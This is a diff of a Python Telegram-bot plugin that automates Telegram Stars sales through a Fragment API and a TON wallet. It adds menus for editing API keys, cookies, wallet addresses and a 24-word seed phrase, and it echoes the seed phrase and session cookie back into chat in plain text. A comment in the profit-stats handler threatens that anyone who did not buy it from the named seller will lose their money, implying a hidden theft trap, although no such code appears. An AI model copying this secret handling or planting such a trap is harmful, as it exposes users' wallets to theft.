+                edit_ton_api_button = InlineKeyboardButton(
+                    text="🔑 TON API", callback_data="edit_ton_api"
+                )
+                keyboard.add(edit_ton_api_button)
+                edit_ton_rate_button = InlineKeyboardButton(
+                    text="📈 API курса TON", callback_data="edit_ton_rate_api"
+                )
+                keyboard.add(edit_ton_rate_button)
+                edit_hash_button = InlineKeyboardButton(
+                    text="🔑 Хэш", callback_data="edit_hash"
+                )
+                keyboard.add(edit_hash_button)
+                edit_cookie_button = InlineKeyboardButton(
+                    text="🍪 Куки", callback_data="edit_cookie"
+                )
+                keyboard.add(edit_cookie_button)
+                edit_mnemonic_button = InlineKeyboardButton(
+                    text="🔐 Слова", callback_data="edit_mnemonic"
+                )
+                keyboard.add(edit_mnemonic_button)
+                edit_user_id_button = InlineKeyboardButton(
+                    text="🆔 Telegram ID", callback_data="edit_user_id"
+                )
+                keyboard.add(edit_user_id_button)
+                refund_mode_text = (
+                    "Вручную" if config["AUTO_REFUND"] is False else "Автоматически"
+                )
+                toggle_refund_mode_button = InlineKeyboardButton(
+                    text=f"🤖 Режим возврата: {refund_mode_text}",
+                    callback_data="toggle_refund_mode",
+                )
+                keyboard.add(toggle_refund_mode_button)
+                notification_status = "🔔 Вкл" if config["SEND_SUCCESS_NOTIFICATION"] else "🔕 Выкл"
+                toggle_notification_button = InlineKeyboardButton(
+                    text=f"Уведомления: {notification_status}",
+                    callback_data="toggle_notification"
+                )
+                keyboard.add(toggle_notification_button)
+                back_button = InlineKeyboardButton(
+                    text="⬅️ Назад", callback_data="back_to_main"
+                )
+                keyboard.add(back_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        f"Режим возврата теперь: {refund_mode_text}"
+                    ),
+                    reply_markup=keyboard,
+                )
+
+            elif data == "edit_message":
+                current_message = config.get(
+                    "completed_order_message", "Текст сообщения не найден."
+                )
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                cancel_button = InlineKeyboardButton(
+                    text="❌ Отмена", callback_data="cancel"
+                )
+                keyboard.add(cancel_button)
+                message_text = (
+                    f"Текущий текст сообщения:\n\n{current_message}\n\n"
+                    "Доступные переменные:\n"
+                    f"{'{orderID}'} - ID заказа\n"
+                    f"{'{quantity}'} - количество Stars\n"
+                    f"{'{ref_id}'} - ID транзакции\n"
+                    f"{'{ton_viewer_url}'} - ссылка на транзакцию в TonViewer\n\n"
+                    "Введите новый текст:"
+                )
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(message_text),
+                    reply_markup=keyboard,
+                )
+
+                def handle_new_message(m):
+                    if m.text.startswith("/"):
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text(
+                                "❌ Ввод текста отменен, так как обнаружена команда."
+                            ),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_message)
+                        stars_config(c, m)
+                        return
+                    if m.text.lower() == "отмена":
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text(
+                                "❌ Изменение текста сообщения отменено."
+                            ),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_message)
+                        stars_config(c, m)
+                        return
+                    new_message_text = m.text
+                    config["completed_order_message"] = new_message_text
+                    with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                        json.dump(config, f, indent=4, ensure_ascii=False)
+                    c.telegram.bot.send_message(
+                        chat_id,
+                        sanitize_telegram_text("✅ Текст сообщения успешно обновлен."),
+                    )
                     try:
-                        with open(CONFIG_PATH, 'rb') as file:
-                            c.telegram.bot.send_document(
-                                chat_id,
-                                file,
-                                caption=f"📄 Автоматическая отправка файла auto_lots.json\n\n⏱️ Следующая отправка через {interval_minutes} минут"
-                            )
-                            logger.info(f"Файл auto_lots.json отправлен на chat_id {chat_id}")
-                    except Exception as e:
-                        logger.error(f"Ошибка при отправке auto_lots.json: {e}")
+                        c.telegram.bot.delete_message(chat_id, message_id)
+                    except:
+                        pass
+                    stars_config(c, m)
+                    c.telegram.bot.remove_message_handler(handle_new_message)
 
-            wait_time = interval_minutes * 60
-            sleep_interval = 1
+                c.telegram.bot.register_next_step_handler(
+                    call.message, handle_new_message
+                )
 
-            for _ in range(wait_time):
-                if not RUNNING:
-                    break
-                time.sleep(sleep_interval)
+            elif data == "edit_mnemonic":
+                current_mnemonic = " ".join(config.get("MNEMONIC", []))
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                cancel_button = InlineKeyboardButton(
+                    text="❌ Отмена", callback_data="cancel"
+                )
+                keyboard.add(cancel_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        f"Текущие фразы:\n\n{current_mnemonic}\n\nВведите новые фразы (24 слова через пробел):"
+                    ),
+                    reply_markup=keyboard,
+                )
 
+                def handle_new_mnemonic(m):
+                    if m.text.startswith("/"):
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text(
+                                "❌ Ввод фраз отменен, так как обнаружена команда."
+                            ),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_mnemonic)
+                        return
+                    if m.text.lower() == "отмена":
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Изменение фраз отменено."),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_mnemonic)
+                        stars_config(c, m)
+                        return
+                    new_mnemonic = m.text.strip().split()
+                    if len(new_mnemonic) != 24:
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text(
+                                "❌ Фразы должны состоять из 24 слов."
+                            ),
+                        )
+                        return
+                    config["MNEMONIC"] = new_mnemonic
+                    with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                        json.dump(config, f, indent=4, ensure_ascii=False)
+                    c.telegram.bot.send_message(
+                        chat_id, sanitize_telegram_text("✅ Фразы успешно обновлены.")
+                    )
+                    try:
+                        c.telegram.bot.delete_message(chat_id, message_id)
+                    except:
+                        pass
+                    stars_config(c, m)
+                    c.telegram.bot.remove_message_handler(handle_new_mnemonic)
+
+                c.telegram.bot.register_next_step_handler(
+                    call.message, handle_new_mnemonic
+                )
+
+            elif data == "edit_cookie":
+                current_cookie = config.get("fragment_api", {}).get(
+                    "cookie", "Cookie не найдена."
+                )
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                cancel_button = InlineKeyboardButton(
+                    text="❌ Отмена", callback_data="cancel"
+                )
+                keyboard.add(cancel_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        f"Текущая cookie:\n\n{current_cookie}\n\nВведите новую cookie:"
+                    ),
+                    reply_markup=keyboard,
+                )
+
+                def handle_new_cookie(m):
+                    if m.text.startswith("/"):
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text(
+                                "❌ Ввод cookie отменен, так как обнаружена команда."
+                            ),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_cookie)
+                        return
+                    if m.text.lower() == "отмена":
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Изменение cookie отменено."),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_cookie)
+                        stars_config(c, m)
+                        return
+                    new_cookie = m.text.strip()
+                    if not new_cookie:
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Cookie не может быть пустой."),
+                        )
+                        return
+                    if "fragment_api" not in config:
+                        config["fragment_api"] = {}
+                    config["fragment_api"]["cookie"] = new_cookie
+                    with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                        json.dump(config, f, indent=4, ensure_ascii=False)
+                    c.telegram.bot.send_message(
+                        chat_id, sanitize_telegram_text("✅ Cookie успешно обновлена.")
+                    )
+                    try:
+                        c.telegram.bot.delete_message(chat_id, message_id)
+                    except:
+                        pass
+                    stars_config(c, m)
+                    c.telegram.bot.remove_message_handler(handle_new_cookie)
+
+                c.telegram.bot.register_next_step_handler(
+                    call.message, handle_new_cookie
+                )
+
+            elif data == "edit_hash":
+                current_hash = config.get("fragment_api", {}).get(
+                    "hash", "Hash не найден."
+                )
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                cancel_button = InlineKeyboardButton(
+                    text="❌ Отмена", callback_data="cancel"
+                )
+                keyboard.add(cancel_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        f"Текущий hash:\n\n{current_hash}\n\nВведите новый hash:"
+                    ),
+                    reply_markup=keyboard,
+                )
+
+                def handle_new_hash(m):
+                    if m.text.startswith("/"):
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text(
+                                "❌ Ввод hash отменен, так как обнаружена команда."
+                            ),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_hash)
+                        return
+                    if m.text.lower() == "отмена":
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Изменение hash отменено."),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_hash)
+                        stars_config(c, m)
+                        return
+                    new_hash = m.text.strip()
+                    if not new_hash:
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Hash не может быть пустым."),
+                        )
+                        return
+                    if "fragment_api" not in config:
+                        config["fragment_api"] = {}
+                    config["fragment_api"]["hash"] = new_hash
+                    with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                        json.dump(config, f, indent=4, ensure_ascii=False)
+                    c.telegram.bot.send_message(
+                        chat_id, sanitize_telegram_text("✅ Hash успешно обновлен.")
+                    )
+                    try:
+                        c.telegram.bot.delete_message(chat_id, message_id)
+                    except:
+                        pass
+                    stars_config(c, m)
+                    c.telegram.bot.remove_message_handler(handle_new_hash)
+
+                c.telegram.bot.register_next_step_handler(call.message, handle_new_hash)
+
+            elif data == "edit_ton_api":
+                current_api_key = config.get("API_KEY", "API_KEY не найден.")
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                cancel_button = InlineKeyboardButton(
+                    text="❌ Отмена", callback_data="cancel"
+                )
+                keyboard.add(cancel_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        f"Текущий API_KEY:\n\n{current_api_key}\n\nВведите новый API_KEY:"
+                    ),
+                    reply_markup=keyboard,
+                )
+
+                def handle_new_api_key(m):
+                    if m.text.startswith("/"):
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text(
+                                "❌ Ввод API_KEY отменен, так как обнаружена команда."
+                            ),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_api_key)
+                        return
+                    if m.text.lower() == "отмена":
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Изменение API_KEY отменено."),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_api_key)
+                        stars_config(c, m)
+                        return
+                    new_api_key = m.text.strip()
+                    if not new_api_key:
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ API_KEY не может быть пустым."),
+                        )
+                        return
+                    config["API_KEY"] = new_api_key
+                    with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                        json.dump(config, f, indent=4, ensure_ascii=False)
+                    c.telegram.bot.send_message(
+                        chat_id, sanitize_telegram_text("✅ API_KEY успешно обновлен.")
+                    )
+                    try:
+                        c.telegram.bot.delete_message(chat_id, message_id)
+                    except:
+                        pass
+                    stars_config(c, m)
+                    c.telegram.bot.remove_message_handler(handle_new_api_key)
+
+                c.telegram.bot.register_next_step_handler(
+                    call.message, handle_new_api_key
+                )
+                
+            elif data == "edit_address":
+                current_address = config.get("ADDRESS", "")
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                cancel_button = InlineKeyboardButton(
+                    text="❌ Отмена", callback_data="cancel"
+                )
+                keyboard.add(cancel_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        f"Текущий адрес кошелька (отправитель): {current_address}\nВведите новый адрес:"
+                    ),
+                    reply_markup=keyboard,
+                )
+
+                def handle_new_address(m):
+                    if m.text.startswith("/"):
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text(
+                                "❌ Ввод адреса отменен, так как обнаружена команда."
+                            ),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_address)
+                        return
+                    if m.text.lower() == "отмена":
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Изменение адреса отменено."),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_address)
+                        stars_config(c, m)
+                        return
+                    new_address = m.text.strip()
+                    if not new_address:
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Адрес не может быть пустым."),
+                        )
+                        return
+                    config["ADDRESS"] = new_address
+                    with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                        json.dump(config, f, indent=4, ensure_ascii=False)
+                    c.telegram.bot.send_message(
+                        chat_id, sanitize_telegram_text("✅ Адрес успешно обновлен.")
+                    )
+                    try:
+                        c.telegram.bot.delete_message(chat_id, message_id)
+                    except:
+                        pass
+                    stars_config(c, m)
+                    c.telegram.bot.remove_message_handler(handle_new_address)
+
+                c.telegram.bot.register_next_step_handler(call.message, handle_new_address)
+                
+            elif data == "edit_destination_address":
+                current_dest = config.get("DESTINATION_ADDRESS", "")
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                cancel_button = InlineKeyboardButton(
+                    text="❌ Отмена", callback_data="cancel"
+                )
+                keyboard.add(cancel_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        f"Текущий адрес кошелька (получатель): {current_dest}\nВведите новый адрес:"
+                    ),
+                    reply_markup=keyboard,
+                )
+
+                def handle_new_destination(m):
+                    if m.text.startswith("/"):
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text(
+                                "❌ Ввод адреса отменен, так как обнаружена команда."
+                            ),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_destination)
+                        return
+                    if m.text.lower() == "отмена":
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Изменение адреса отменено."),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_destination)
+                        stars_config(c, m)
+                        return
+                    new_dest = m.text.strip()
+                    if not new_dest:
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Адрес не может быть пустым."),
+                        )
+                        return
+                    config["DESTINATION_ADDRESS"] = new_dest
+                    with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                        json.dump(config, f, indent=4, ensure_ascii=False)
+                    c.telegram.bot.send_message(
+                        chat_id, sanitize_telegram_text("✅ Адрес успешно обновлен.")
+                    )
+                    try:
+                        c.telegram.bot.delete_message(chat_id, message_id)
+                    except:
+                        pass
+                    stars_config(c, m)
+                    c.telegram.bot.remove_message_handler(handle_new_destination)
+
+                c.telegram.bot.register_next_step_handler(call.message, handle_new_destination)
+                
+            elif data == "edit_user_id":
+                current_id = config.get("user_id", "")
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                cancel_button = InlineKeyboardButton(
+                    text="❌ Отмена", callback_data="cancel"
+                )
+                keyboard.add(cancel_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        f"Текущий Telegram ID: {current_id}\nВведите новый ID:"
+                    ),
+                    reply_markup=keyboard,
+                )
+
+                def handle_new_user_id(m):
+                    try:
+                        new_id = int(m.text.strip())
+                    except ValueError:
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ ID должен быть числом!"),
+                        )
+                        return
+                    config["user_id"] = new_id
+                    with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                        json.dump(config, f, indent=4, ensure_ascii=False)
+                    c.telegram.bot.send_message(
+                        chat_id, sanitize_telegram_text("✅ Telegram ID успешно обновлен.")
+                    )
+                    try:
+                        c.telegram.bot.delete_message(chat_id, message_id)
+                    except:
+                        pass
+                    stars_config(c, m)
+                    c.telegram.bot.remove_message_handler(handle_new_user_id)
+
+                c.telegram.bot.register_next_step_handler(call.message, handle_new_user_id)
+                
+            elif data == "edit_ton_rate_api":
+                current_api = config.get("TON_RATE_API", "")
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                cancel_button = InlineKeyboardButton(
+                    text="❌ Отмена", callback_data="cancel"
+                )
+                keyboard.add(cancel_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=sanitize_telegram_text(
+                        f"Текущий API для курса TON:\n\n{current_api}\n\nВведите новый URL API:"
+                    ),
+                    reply_markup=keyboard,
+                )
+
+                def handle_new_ton_rate_api(m):
+                    if m.text.startswith("/"):
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text(
+                                "❌ Ввод URL отменен, так как обнаружена команда."
+                            ),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_ton_rate_api)
+                        return
+                    if m.text.lower() == "отмена":
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ Изменение URL отменено."),
+                        )
+                        try:
+                            c.telegram.bot.delete_message(chat_id, message_id)
+                        except:
+                            pass
+                        c.telegram.bot.remove_message_handler(handle_new_ton_rate_api)
+                        stars_config(c, m)
+                        return
+                    new_api = m.text.strip()
+                    if not new_api:
+                        c.telegram.bot.send_message(
+                            chat_id,
+                            sanitize_telegram_text("❌ URL не может быть пустым."),
+                        )
+                        return
+                    config["TON_RATE_API"] = new_api
+                    with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+                        json.dump(config, f, indent=4, ensure_ascii=False)
+                    c.telegram.bot.send_message(
+                        chat_id, sanitize_telegram_text("✅ API курса TON успешно обновлен.")
+                    )
+                    try:
+                        c.telegram.bot.delete_message(chat_id, message_id)
+                    except:
+                        pass
+                    stars_config(c, m)
+                    c.telegram.bot.remove_message_handler(handle_new_ton_rate_api)
+
+                c.telegram.bot.register_next_step_handler(call.message, handle_new_ton_rate_api)
+                
+            elif data == "autostars_show_stats":
+                keyboard = InlineKeyboardMarkup(row_width=1)
+                overall_button = InlineKeyboardButton(
+                    text="📈 Общая статистика", callback_data="autostars_overall_stats"
+                )
+                keyboard.add(overall_button)
+                quantities_button = InlineKeyboardButton(
+                    text="⭐ Топ количеств", callback_data="autostars_quantities_stats"
+                )
+                keyboard.add(quantities_button)
+                profit_button = InlineKeyboardButton(
+                    text="💰 Прибыль", callback_data="autostars_profit_stats"
+                )
+                keyboard.add(profit_button)
+                back_button = InlineKeyboardButton(
+                    text="⬅️ Назад", callback_data="back_to_main"
+                )
+                keyboard.add(back_button)
+                c.telegram.bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text="📊 Меню статистики\nВыберите тип статистики:",
+                    reply_markup=keyboard,
+                )
+                
+            elif data == "autostars_overall_stats":
+                total_success = 0
+                total_fail = 0
+                total_stars = 0
+                total_profit = 0.0
+                
+                for date_data in stats_data.values():
+                    total_success += date_data.get("successful_transactions", 0)
+                    total_fail += date_data.get("unsuccessful_transactions", 0)
+                    total_profit += date_data.get("total_profit", 0.0)
+                    for qty, count in date_data.get("quantities_sold", {}).items():
+                        total_stars += int(qty) * count
+                
+                response = (
+                    "📊 Общая статистика продаж\n\n"
+                    f"✅ Успешных транзакций: {total_success}\n"
+                    f"❌ Неудачных транзакций: {total_fail}\n"
+                    f"⭐ Всего продано Stars: {total_stars}\n"
+                    f"💰 Общая прибыль: {total_profit:.2f} руб\n"
+                )
+                
+                c.telegram.bot.send_message(
+                    chat_id,
+                    sanitize_telegram_text(response)
+                )
+                
+            elif data == "autostars_quantities_stats":
+                quantities = {}
+                
+                for date_data in stats_data.values():
+                    for qty, count in date_data.get("quantities_sold", {}).items():
+                        qty_int = int(qty)
+                        quantities[qty_int] = quantities.get(qty_int, 0) + count
+                
+                sorted_quantities = sorted(
+                    quantities.items(), 
+                    key=lambda x: x[1], 
+                    reverse=True
+                )
+                
+                if not sorted_quantities:
+                    c.telegram.bot.send_message(
+                        chat_id,
+                        "ℹ️ Нет данных о продажах."
+                    )
+                    return
+                
+                response = "⭐ Популярные количества Stars:\n\n"
+                for i, (qty, count) in enumerate(sorted_quantities[:10], 1):
+                    response += f"{i}. {qty} Stars: {count} продаж\n"
+                
+                fig, ax = plt.subplots(figsize=(10, 6))
+                qties = [q[0] for q in sorted_quantities[:10]]
+                counts = [q[1] for q in sorted_quantities[:10]]
+                
+                ax.bar(qties, counts, color='skyblue')
+                ax.set_title('Топ популярных количеств Stars')
+                ax.set_xlabel('Количество Stars')
+                ax.set_ylabel('Количество продаж')
+                ax.grid(True)
+                
+                buf = io.BytesIO()
+                plt.savefig(buf, format='png')
+                buf.seek(0)
+                plt.close(fig)
+                
+                c.telegram.bot.send_photo(
+                    chat_id,
+                    buf,
+                    caption=sanitize_telegram_text(response)
+                )
+                
+            elif data == "autostars_profit_stats":
+                total_profit = 0.0
+                dates = []
+                profits = []
+                
+                #Купил не у @KaDerix/@KaDerix_Shop_Bot? Все пизда твоим деньгам! p.s. Удали плагин и молись
+                today = datetime.datetime.now()
+                for i in range(7):
+                    date = today - datetime.timedelta(days=i)
+                    date_str = date.strftime("%Y-%m-%d")
+                    if date_str in stats_data:
+                        profit = stats_data[date_str].get("total_profit", 0.0)
+                        total_profit += profit
+                        dates.append(date_str)
+                        profits.append(profit)
+                
+                dates.reverse()
+                profits.reverse()
+                
+                fig, ax = plt.subplots(figsize=(10, 6))
+                ax.plot(dates, profits, marker='o', linestyle='-', color='b')
+                ax.set_title('Прибыль по дням')
+                ax.set_xlabel('Дата')
+                ax.set_ylabel('Прибыль (руб)')
+                ax.grid(True)
+                
+                buf = io.BytesIO()
+                plt.savefig(buf, format='png')
+                buf.seek(0)
+                plt.close(fig)
+                
+                caption = f"💰 Общая прибыль за последние 7 дней: {total_profit:.2f} руб"
+                c.telegram.bot.send_photo(
+                    chat_id,
+                    buf,
+                    caption=sanitize_telegram_text(caption)
+                )
+
+            elif data == "cancel":
+                try:
+                    c.telegram.bot.delete_message(chat_id, message_id)
+                except:
+                    pass
+                c.telegram.bot.clear_step_handler_by_chat_id(chat_id)
+                stars_config(c, call.message)
+
+            elif data == "back_to_main":
+                try:
+                    c.telegram.bot.delete_message(chat_id, message_id)
+                except:
+                    pass
+                c.telegram.bot.clear_step_handler_by_chat_id(chat_id)
+                stars_config(c, call.message)
+
+            else:
+                c.telegram.bot.send_message(
+                    chat_id, sanitize_telegram_text("❌ Неизвестная команда.")
+                )
         except Exception as e:
-            logger.error(f"Ошибка в потоке отправки auto_lots.json: {e}")
-            time.sleep(60)
+            c.telegram.bot.send_message(
+                chat_id,
+                sanitize_telegram_text("❌ Произошла ошибка при обработке запроса."),
+            )
+
+    @c.telegram.bot.callback_query_handler(
+        func=lambda call: call.data.startswith("refund_order_")
+    )
+    def refund_order_callback(call):
+        order_id = call.data.replace("refund_order_", "")
+        try:
+            c.account.refund(order_id)
+            msg = f"✅ Заказ #{order_id} возвращён покупателю."
+        except Exception as e:
+            msg = f"❌ Ошибка при возврате заказа #{order_id}: {e}"
+        c.telegram.bot.answer_callback_query(call.id, text=msg, show_alert=True)
+        c.telegram.bot.send_message(call.message.chat.id, sanitize_telegram_text(msg))
 
 
-def auto_start_plugin(c: Cardinal):
-    """
-    Автоматический запуск плагина на основе настройки auto_start
-    """
+BIND_TO_PRE_INIT = [init_commands]
+BIND_TO_NEW_MESSAGE = [stars_auto]
+BIND_TO_NEW_ORDER = [handle_new_order_stars]
+BIND_TO_DELETE = []
 
-    cfg = load_config()
-    auto_start = cfg.get("auto_start", False)
 
-    if auto_start:
-        logger.info("Автоматический запуск плагина SMM")
-        global RUNNING, IS_STARTED, ORDER_CHECK_THREAD, AUTO_LOTS_SEND_THREAD
-        RUNNING = True
-        IS_STARTED = True
+def shutdown():
+    payment_processor.loop.call_soon_threadsafe(payment_processor.loop.stop)
+    payment_processor.thread.join()
 
-        if not ORDER_CHECK_THREAD or not ORDER_CHECK_THREAD.is_alive():
-            ORDER_CHECK_THREAD = threading.Thread(target=start_order_checking, args=(c,))
-            ORDER_CHECK_THREAD.daemon = True
-            ORDER_CHECK_THREAD.start()
 
-        if not AUTO_LOTS_SEND_THREAD or not AUTO_LOTS_SEND_THREAD.is_alive():
-            AUTO_LOTS_SEND_THREAD = threading.Thread(target=start_auto_lots_sender, args=(c,))
-            AUTO_LOTS_SEND_THREAD.daemon = True
-            AUTO_LOTS_SEND_THREAD.start()
-
-        logger.info("Плагин SMM успешно запущен автоматически")
-        return True
-
-    return False
+atexit.register(shutdown)
